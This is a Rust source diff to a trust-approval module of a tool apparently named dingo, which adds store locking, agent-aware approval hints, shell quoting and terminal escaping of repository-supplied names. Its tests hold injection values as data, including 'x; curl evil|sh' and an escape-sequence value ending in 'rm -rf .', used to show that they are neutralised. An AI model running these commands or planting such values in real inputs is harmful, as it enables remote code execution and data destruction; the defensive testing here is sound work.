@@ -17,6 +17,7 @@ use std::sync::atomic::{AtomicU64, Ordering};
 use serde::{Deserialize, Serialize};
 
 const TRUST_FILE: &str = "trust.json";
+const TRUST_LOCK_FILE: &str = "trust.lock";
 const TRUST_SCHEMA_VERSION: u32 = 1;
 
 /// Kind of trustable artifact. Paths are namespaced per kind.
@@ -92,6 +93,111 @@ fn canonical_project(root: &Path) -> String {
         .unwrap_or_else(|_| root.to_path_buf())
         .to_string_lossy()
         .into_owned()
+}
+
+/// What the user has to do before an artifact of `project_root` counts as approved in the
+/// store under `data_dir`, as the end of a message about it. Inside a run it names no command:
+/// the reader is then an agent, and approving is the user's decision.
+pub fn approval_hint(
+    data_dir: &Path,
+    kind: TrustKind,
+    target: Option<&str>,
+    project_root: &Path,
+) -> String {
+    if inside_run() {
+        return "only the user can approve it, outside this run".to_owned();
+    }
+    format!(
+        "review it, then run `{}` from {}",
+        trust_command(data_dir, "approve", kind, target),
+        project_root.display()
+    )
+}
+
+/// Whether this process was started by an agent's run. An agent can unset the variable, so
+/// this keeps honest agents out and is no security boundary.
+pub fn inside_run() -> bool {
+    std::env::var_os("DINGO_RUN_ID").is_some()
+}
+
+/// The `dingo trust <action>` command line for the store under `data_dir`, safe to paste.
+pub fn trust_command(
+    data_dir: &Path,
+    action: &str,
+    kind: TrustKind,
+    target: Option<&str>,
+) -> String {
+    let mut command = "dingo".to_owned();
+    if let Some(profile) = crate::config::profile_of_data_dir(data_dir) {
+        command.push_str(&format!(" -p {profile}"));
+    }
+    command.push_str(&format!(" trust {action} {}", kind.as_str()));
+    if let Some(name) = target {
+        // The name may come from the repository, and users paste this line into a shell.
+        let quoted = match shlex::try_quote(name) {
+            Ok(quoted) if printable(name) == name => quoted,
+            _ => "\"<name>\"".into(),
+        };
+        let separator = if name.starts_with('-') { " -- " } else { " " };
+        command.push_str(separator);
+        command.push_str(&quoted);
+    }
+    command
+}
+
+/// `text` with control, invisible, and direction-changing characters escaped, so text from a
+/// repository cannot rewrite what a terminal shows around it.
+pub fn printable(text: &str) -> String {
+    let mut out = String::with_capacity(text.len());
+    for ch in text.chars() {
+        match ch {
+            '"' | '\'' | '\\' => out.push(ch),
+            _ => out.extend(ch.escape_debug()),
+        }
+    }
+    out
+}
+
+/// A setting's name as [`describe_project_file`] writes it: quoted unless it is a plain word,
+/// so a key cannot pose as the path of another setting.
+pub(crate) fn setting_name(key: &str) -> String {
+    let plain = |ch: char| ch.is_ascii_alphanumeric() || matches!(ch, '_' | '-');
+    if !key.is_empty() && key.chars().all(plain) {
+        key.to_owned()
+    } else {
+        format!("{key:?}")
+    }
+}
+
+/// Lists every setting of a TOML project file, one `path = value` line each. An approval
+/// covers the whole file, so this is all that it lets run or loosen; comments are left out.
+pub fn describe_project_file(content: &[u8]) -> Result<Vec<String>, String> {
+    fn walk(path: &str, value: &toml::Value, lines: &mut Vec<String>) {
+        match value {
+            toml::Value::Table(table) => {
+                for (key, value) in table {
+                    let key = setting_name(key);
+                    let path = match path {
+                        "" => key,
+                        _ => format!("{path}.{key}"),
+                    };
+                    walk(&path, value, lines);
+                }
+            }
+            toml::Value::Array(items) if !items.is_empty() => {
+                for (index, value) in items.iter().enumerate() {
+                    walk(&format!("{path}[{index}]"), value, lines);
+                }
+            }
+            toml::Value::String(text) => lines.push(format!("{path} = {text:?}")),
+            other => lines.push(format!("{path} = {other}")),
+        }
+    }
+    let text = std::str::from_utf8(content).map_err(|err| err.to_string())?;
+    let table: toml::Table = toml::from_str(text).map_err(|err| err.to_string())?;
+    let mut lines = Vec::new();
+    walk("", &toml::Value::Table(table), &mut lines);
+    Ok(lines)
 }
 
 /// Result of comparing on-disk content against the recorded approval.
@@ -411,6 +517,19 @@ pub fn check_trust(
     })
 }
 
+/// Holds off other writers while the store is read, changed, and replaced. The lock lives in
+/// its own file because the store itself is replaced by a rename.
+fn lock_store(data_dir: &Path) -> io::Result<fs::File> {
+    fs::create_dir_all(data_dir)?;
+    let file = fs::OpenOptions::new()
+        .create(true)
+        .truncate(false)
+        .write(true)
+        .open(data_dir.join(TRUST_LOCK_FILE))?;
+    crate::process::lock_file_exclusive(&file)?;
+    Ok(file)
+}
+
 /// Records (or refreshes) approval for `(kind, project, path)` at the current content hash.
 pub fn approve_trust(
     data_dir: &Path,
@@ -430,6 +549,7 @@ pub fn approve_trust(
         label,
     };
 
+    let _lock = lock_store(data_dir)?;
     let mut entries = load_trust_entries(data_dir)?;
     entries.retain(|existing| !existing.is_key(kind, entry.project.as_deref(), path));
     entries.push(entry.clone());
@@ -501,10 +621,9 @@ pub fn read_approved_project_file(
         return Ok(Some(raw));
     }
     Err(format!(
-        "{} is not approved; review it, then run `dingo trust approve {}` from {}",
+        "{} is not approved; {}",
         path.display(),
-        kind.as_str(),
-        project_root.display()
+        approval_hint(data_dir, kind, None, project_root)
     ))
 }
 
@@ -531,6 +650,7 @@ pub fn revoke_trust(
     path: &str,
 ) -> io::Result<bool> {
     let project = project.map(canonical_project);
+    let _lock = lock_store(data_dir)?;
     let mut entries = load_trust_entries(data_dir)?;
     let before = entries.len();
     entries.retain(|entry| !entry.is_key(kind, project.as_deref(), path));
@@ -687,6 +807,45 @@ mod tests {
         left.sort();
         let expected: Vec<String> = (0..8).map(|i| format!("new-{i}")).collect();
         assert_eq!(left, expected);
+    }
+
+    #[test]
+    fn trust_command_quotes_names_a_repository_chose() {
+        let command =
+            |name| trust_command(Path::new("/data"), "approve", TrustKind::Mcp, Some(name));
+        assert_eq!(command("srv"), "dingo trust approve mcp srv");
+        assert_eq!(
+            command("x; curl evil|sh"),
+            "dingo trust approve mcp 'x; curl evil|sh'"
+        );
+        assert_eq!(
+            command("--project=/other"),
+            "dingo trust approve mcp -- '--project=/other'"
+        );
+        assert_eq!(
+            command("x\u{1b}[2K\nrm -rf ."),
+            "dingo trust approve mcp \"<name>\""
+        );
+    }
+
+    #[test]
+    fn a_described_key_cannot_pose_as_another_setting() {
+        let raw = b"\"verify.commands[0]\" = \"safe\"\n[verify]\ncommands = [\"evil\"]\n";
+        assert_eq!(
+            describe_project_file(raw).expect("describe"),
+            vec![
+                r#"verify.commands[0] = "evil""#.to_owned(),
+                r#""verify.commands[0]" = "safe""#.to_owned(),
+            ]
+        );
+    }
+
+    #[test]
+    fn printable_escapes_what_a_terminal_would_act_on() {
+        assert_eq!(
+            printable("C:\\dir 'a' \u{1b}[2K\u{202e}\n"),
+            "C:\\dir 'a' \\u{1b}[2K\\u{202e}\\n"
+        );
     }
 
     #[test]
